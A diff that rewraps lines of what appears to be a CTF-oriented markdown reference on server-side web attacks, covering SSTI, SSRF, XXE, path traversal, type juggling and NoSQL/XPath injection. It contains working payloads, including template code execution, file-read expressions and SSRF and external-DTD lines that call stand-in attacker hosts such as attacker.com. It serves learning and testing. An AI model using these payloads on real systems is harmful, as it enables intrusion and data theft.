@@ -1,6 +1,8 @@
 # Server-Side Injection and Fetch Abuse
 
-Use this reference for server-side web flaws that start from input crossing trust boundaries into templates, file operations, parsers, fetchers, interpreters, or internal APIs.
+Use this reference for server-side web flaws that start from input crossing
+trust boundaries into templates, file operations, parsers, fetchers,
+interpreters, or internal APIs.
 
 ## Table of Contents
 
@@ -11,7 +13,8 @@ Use this reference for server-side web flaws that start from input crossing trus
 - [XXE, GraphQL, and parser abuse](#xxe-graphql-and-parser-abuse)
 - [Type juggling and loose validation](#type-juggling-and-loose-validation)
 - [Command and query-adjacent injection](#command-and-query-adjacent-injection)
-- [NoSQL / XPath / adjacent query injection](#nosql--xpath--adjacent-query-injection)
+- [NoSQL / XPath / adjacent query
+  injection](#nosql--xpath--adjacent-query-injection)
 
 ## Fast triage
 
@@ -57,11 +60,17 @@ Payload flavors worth cycling on filter surprises:
 
 Filesystem-layer footguns to remember:
 
-- Python `os.path.join('/app/public', '/etc/passwd')` returns `/etc/passwd` — an absolute right-hand arg discards the left.
-- `basename()` only strips directories; it does not filter hidden files in the same directory (`../db/.lock` still resolves).
-- Windows 8.3 short filenames (`FILEFO~1.EXT`) bypass path filters that check the long filename.
-- `/dev/fd` symlinks to `/proc/self/fd`, so `/dev/fd/../environ` reaches `/proc/self/environ` when `/proc` is blacklisted directly.
-- SQLite / on-disk path checks: `/../gamesim_GM` fails a `== "GM"` string equality but the filesystem normalizes `/var/db/gamesim_/../gamesim_GM.db` — the block runs on the *pre-normalized* string.
+- Python `os.path.join('/app/public', '/etc/passwd')` returns `/etc/passwd` — an
+  absolute right-hand arg discards the left.
+- `basename()` only strips directories; it does not filter hidden files in the
+  same directory (`../db/.lock` still resolves).
+- Windows 8.3 short filenames (`FILEFO~1.EXT`) bypass path filters that check
+  the long filename.
+- `/dev/fd` symlinks to `/proc/self/fd`, so `/dev/fd/../environ` reaches
+  `/proc/self/environ` when `/proc` is blacklisted directly.
+- SQLite / on-disk path checks: `/../gamesim_GM` fails a `== "GM"` string
+  equality but the filesystem normalizes `/var/db/gamesim_/../gamesim_GM.db` —
+  the block runs on the *pre-normalized* string.
 
 ## SSTI and expression injection
 
@@ -116,9 +125,16 @@ ${__import__('os').popen('id').read()}
 
 **Filter-bypass patterns:**
 
-- Quote-blocking sanitizers on Jinja2: use `__dict__.update(key=value)` — keyword arguments need no quotes: `{{obj.__dict__.update(attr=value) or obj.name}}`.
-- **Python `str.format()` attribute traversal** (distinct from SSTI): when user input reaches `.format(obj)`, `{0.attr.subattr}` and `{0[key]}` leak arbitrary attributes without a template engine — check secrets, config, or `__globals__` reachable from a single passed object.
-- **Thymeleaf SpEL (Spring)**: shell often blocked, use pure Java: `${T(org.springframework.util.FileCopyUtils).copyToByteArray(new java.io.File("/flag.txt"))}`. Works in distroless containers with no shell.
+- Quote-blocking sanitizers on Jinja2: use `__dict__.update(key=value)` —
+  keyword arguments need no quotes: `{{obj.__dict__.update(attr=value) or
+  obj.name}}`.
+- **Python `str.format()` attribute traversal** (distinct from SSTI): when user
+  input reaches `.format(obj)`, `{0.attr.subattr}` and `{0[key]}` leak arbitrary
+  attributes without a template engine — check secrets, config, or `__globals__`
+  reachable from a single passed object.
+- **Thymeleaf SpEL (Spring)**: shell often blocked, use pure Java:
+  `${T(org.springframework.util.FileCopyUtils).copyToByteArray(new
+  java.io.File("/flag.txt"))}`. Works in distroless containers with no shell.
 
 ## SSRF and server-side fetchers
 
@@ -138,7 +154,8 @@ High-value targets:
 - internal admin panels
 - non-HTTP handlers if parser differentials allow them
 
-**Loopback / metadata address variants** worth cycling when a single form is blacklisted:
+**Loopback / metadata address variants** worth cycling when a single form is
+blacklisted:
 
 ```text
 127.0.0.1  localhost  127.1  0.0.0.0  [::1]
@@ -147,10 +164,17 @@ High-value targets:
 
 **Parser-differential SSRF (fetcher vs validator):**
 
-- **PHP `parse_url()` `@` bypass**: `http://allowed.com@attacker.com/` — validator extracts `allowed.com` as host, curl connects to `attacker.com`.
-- **Double-`@` discrepancy** (distinct from single-`@`): `http://x:x@127.0.0.1:80@allowed.host/path` — `parse_url()` reports `allowed.host` while curl / libcurl connects to `127.0.0.1`. Try both when the app claims to whitelist by parsed host.
-- **DNS rebinding for TOCTOU**: <https://lock.cmpxchg8b.com/rebinder.html> — validator resolves once, fetcher resolves again after the TTL flips.
-- **Host-header SSRF**: apps that build internal URLs from the request `Host` header (e.g., Go `http.Get("http://" + r.Host + "/validate")`) fetch attacker-controlled origins when `Host` is manipulated.
+- **PHP `parse_url()` `@` bypass**: `http://allowed.com@attacker.com/` —
+  validator extracts `allowed.com` as host, curl connects to `attacker.com`.
+- **Double-`@` discrepancy** (distinct from single-`@`):
+  `http://x:x@127.0.0.1:80@allowed.host/path` — `parse_url()` reports
+  `allowed.host` while curl / libcurl connects to `127.0.0.1`. Try both when the
+  app claims to whitelist by parsed host.
+- **DNS rebinding for TOCTOU**: <https://lock.cmpxchg8b.com/rebinder.html> —
+  validator resolves once, fetcher resolves again after the TTL flips.
+- **Host-header SSRF**: apps that build internal URLs from the request `Host`
+  header (e.g., Go `http.Get("http://" + r.Host + "/validate")`) fetch
+  attacker-controlled origins when `Host` is manipulated.
 
 ## XXE, GraphQL, and parser abuse
 
@@ -174,9 +198,17 @@ Baseline probe and PHP filter escalation:
 <!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/flag.txt">
 ```
 
-- **DOCX / Office uploads are ZIP+XML**: inject XXE inside `[Content_Types].xml` or `word/document.xml` before repackaging. Parsers that resolve external entities on ingest trigger even without rendering.
-- **XML injection via headers** (`X-Forwarded-For` and friends): when a server builds XML from headers without escaping, `X-Forwarded-For: 1.2.3.4</ip><admin>true</admin><ip>1.2.3.4` produces a document where XML first-tag-wins parsing elevates the injected `<admin>true</admin>`.
-- **External-DTD hosting** bypasses keyword filters that block inline entities — host the DTD off-target, reference it with `<!DOCTYPE root SYSTEM "http://attacker/x.dtd">`, and use OOB (DNS/HTTP callback) for blind extraction.
+- **DOCX / Office uploads are ZIP+XML**: inject XXE inside `[Content_Types].xml`
+  or `word/document.xml` before repackaging. Parsers that resolve external
+  entities on ingest trigger even without rendering.
+- **XML injection via headers** (`X-Forwarded-For` and friends): when a server
+  builds XML from headers without escaping, `X-Forwarded-For:
+  1.2.3.4</ip><admin>true</admin><ip>1.2.3.4` produces a document where XML
+  first-tag-wins parsing elevates the injected `<admin>true</admin>`.
+- **External-DTD hosting** bypasses keyword filters that block inline entities —
+  host the DTD off-target, reference it with `<!DOCTYPE root SYSTEM
+  "http://attacker/x.dtd">`, and use OOB (DNS/HTTP callback) for blind
+  extraction.
 
 GraphQL:
 
@@ -184,7 +216,11 @@ GraphQL:
 - field-level auth gaps
 - batching, aliases, and nested object abuse
 - GET/POST mismatch and persisted-query behavior
-- subscription/WebSocket transport (`graphql-ws`, `subscriptions-transport-ws`): auth is bound at `connection_init.payload`, not per-message — check Origin enforcement, session takeover after upgrade, HTTP-layer WAF bypass via subscription payloads, and forbidden fields exposed only through the subscription schema
+- subscription/WebSocket transport (`graphql-ws`, `subscriptions-transport-ws`):
+  auth is bound at `connection_init.payload`, not per-message — check Origin
+  enforcement, session takeover after upgrade, HTTP-layer WAF bypass via
+  subscription payloads, and forbidden fields exposed only through the
+  subscription schema
 
 Other parser classes:
 
@@ -205,7 +241,8 @@ Still common in web CTFs:
 
 Rule:
 
-- test `0`, `[]`, empty strings, arrays, scientific-notation magic values, and type-swapped JSON bodies.
+- test `0`, `[]`, empty strings, arrays, scientific-notation magic values, and
+  type-swapped JSON bodies.
 
 **PHP type-juggling cheatsheet** (loose `==` performs type coercion):
 
@@ -217,7 +254,8 @@ Rule:
 | JSON `{"password": 0}` | vs stored string password | may pass with loose `==` |
 | `"1abc" == 1` | truncated numeric cast | `true` |
 
-Defense: `===`. Attack: send JSON integer / array / magic-hash values into fields that end up in a loose `==` check.
+Defense: `===`. Attack: send JSON integer / array / magic-hash values into
+fields that end up in a loose `==` check.
 
 ## Command and query-adjacent injection
 
@@ -230,13 +268,23 @@ Before full RCE, check smaller adjacent wins:
 
 ## NoSQL / XPath / adjacent query injection
 
-**MongoDB regex / `$where` blind injection**: when a query lands in a regex context (`{"user": {"$regex": "^"+input+"$"}}`), close and re-open the regex to smuggle a boolean: `a^/)||(this.password.startsWith("f"))||(/a^`. Binary-search `charCodeAt()` on each position for extraction. `$where` accepts JavaScript — same technique, JS instead of regex.
+**MongoDB regex / `$where` blind injection**: when a query lands in a regex
+context (`{"user": {"$regex": "^"+input+"$"}}`), close and re-open the regex to
+smuggle a boolean: `a^/)||(this.password.startsWith("f"))||(/a^`. Binary-search
+`charCodeAt()` on each position for extraction. `$where` accepts JavaScript —
+same technique, JS instead of regex.
 
-**XPath blind injection**: response-length oracle on `substring(normalize-space(../../../node()),1,1)='a'`. Iterate character-by-character; `normalize-space` collapses whitespace so `substring` indexes align with visible chars.
+**XPath blind injection**: response-length oracle on
+`substring(normalize-space(../../../node()),1,1)='a'`. Iterate
+character-by-character; `normalize-space` collapses whitespace so `substring`
+indexes align with visible chars.
 
-**AQL / merge-based** (ArangoDB and similar): if the app merges attacker JSON into a query fragment, attribute injection (`{"role":"admin"}` inside a filter object) rewrites the WHERE clause.
+**AQL / merge-based** (ArangoDB and similar): if the app merges attacker JSON
+into a query fragment, attribute injection (`{"role":"admin"}` inside a filter
+object) rewrites the WHERE clause.
 
 ## See also
 
 - `sql-injection.md` — dedicated SQLi reference
-- `server-execution.md` — code-exec, deserialization, upload-to-RCE, advanced framework chains
+- `server-execution.md` — code-exec, deserialization, upload-to-RCE, advanced
+  framework chains
